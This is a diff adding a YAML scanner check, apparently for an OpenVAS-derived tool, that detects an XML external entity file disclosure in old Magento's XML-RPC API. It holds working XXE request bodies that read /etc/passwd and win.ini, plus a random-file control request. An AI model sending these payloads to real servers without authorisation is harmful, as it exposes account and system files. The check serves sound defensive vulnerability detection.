@@ -1,0 +1,128 @@
+# Magento (CE <= 1.7.0.2 / EE <= 1.12.0.2) — XML external entity file disclosure in the XML-RPC API (/api/xmlrpc)
+#
+# The XML-RPC endpoint of Magento parses the request with external entities enabled and echoes the method name in
+# its fault reply, so an entity placed in <methodName> returns the content of a local file. Disclosed 2012-07-16,
+# no NVD CVE.
+#
+# Detection (QoD 75): POST <dir>/api/xmlrpc with an external entity reading file:///etc/passwd (and, second,
+# file:///windows/win.ini) as the method name must return a root account line ("root:x:0:0:") or the "[fonts]"
+# section. A control request that reads a random absent file must return neither (rules out an endpoint that always
+# answers with a system file). The verdict is computed in a script so the account line, which can hold a password
+# hash, is never copied into the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2012/gb_magento_lfi_16_07_2012.nasl (GPL-2.0-only).
+# Improvement over the NVT: the absent-file control, fail-closed.
+uid: 0a80c902-6631-4996-8f77-dded196235ab
+name: "Magento XML-RPC API XML external entity file disclosure"
+description: |
+  Detects the XML external entity file disclosure in the XML-RPC API (/api/xmlrpc) of Magento.
+
+  The test posts an XML-RPC request whose method name is an external entity reading /etc/passwd (then
+  /windows/win.ini) and reports the finding when the reply carries a root account line or the [fonts] section. A
+  control request that reads a random absent file must return neither, which rules out endpoints that always
+  answer with a system file. The file content is not copied into the finding.
+cves: []
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [magento, php, xxe, file-read, xmlrpc]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ ctl: "noctis" + rand_hex(6) }
+    store_as: q
+
+  - id: init-p1
+    action: set_var
+    var_name: p1
+    var_value: {status: 0, body: ""}
+    loop:
+      over: ["", "/magento", "/shop"]
+      var: adir
+
+  - id: init-p2
+    action: set_var
+    var_name: p2
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, body: ""}
+
+  - id: init-res
+    action: set_var
+    var_name: res
+    var_value: {ok: false}
+
+  - id: p1
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/api/xmlrpc"
+    headers:
+      Content-Type: "text/xml"
+    body: "<?xml version=\"1.0\"?>\n<!DOCTYPE foo [\n<!ELEMENT methodName ANY >\n<!ENTITY xxe SYSTEM \"file:///etc/passwd\" >]>\n<methodCall>\n<methodName>&xxe;</methodName>\n</methodCall>"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: p1
+
+  - id: p2
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/api/xmlrpc"
+    headers:
+      Content-Type: "text/xml"
+    body: "<?xml version=\"1.0\"?>\n<!DOCTYPE foo [\n<!ELEMENT methodName ANY >\n<!ENTITY xxe SYSTEM \"file:///windows/win.ini\" >]>\n<methodCall>\n<methodName>&xxe;</methodName>\n</methodCall>"
+    condition: 'p1.status > 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: p2
+
+  - id: ctl
+    action: http_request
+    method: POST
+    port: "{{port}}"
+    path: "{{adir}}/api/xmlrpc"
+    headers:
+      Content-Type: "text/xml"
+    body: "<?xml version=\"1.0\"?>\n<!DOCTYPE foo [\n<!ELEMENT methodName ANY >\n<!ENTITY xxe SYSTEM \"file:///etc/{{q.ctl}}\" >]>\n<methodCall>\n<methodName>&xxe;</methodName>\n</methodCall>"
+    condition: 'p1.status > 0'
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: check
+    action: script
+    store_as: res
+    condition: 'p1.status > 0 && ctl.status > 0 && type_of(ctl.body) == "string"'
+    code: |
+      let a = if type_of(p1.body) == "string" { p1.body } else { "" };
+      let b = if type_of(p2.body) == "string" { p2.body } else { "" };
+      let hit = ereg("root:[^:\\r\\n]*:0:0:", a) || ereg("\\[fonts\\]", b);
+      let c = ereg("root:[^:\\r\\n]*:0:0:", ctl.body) || ereg("\\[fonts\\]", ctl.body);
+      #{ ok: hit && !c }
+
+  - id: report
+    action: match
+    source: res.ok
+    pattern: "^true$"
+    condition: "res.ok"
+    on_match:
+      finding:
+        title: "Magento XML-RPC API XML external entity file disclosure"
+        description: "An external entity placed in the method name of an XML-RPC request to /api/xmlrpc returned the content of a system file (a root account line of /etc/passwd or the [fonts] section of win.ini), while an absent file returned none: the XML parser resolves external entities, so any file the web server can read can be disclosed."
+        remediation: "Upgrade Magento to a release that disables external entity loading in the XML-RPC API (or apply the vendor patch SUPEE for this issue), or block /api/xmlrpc."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "POST {{adir}}/api/xmlrpc with an external entity reading /etc/passwd on port {{port}} returned a system file; a random absent file did not"
+      stop: true
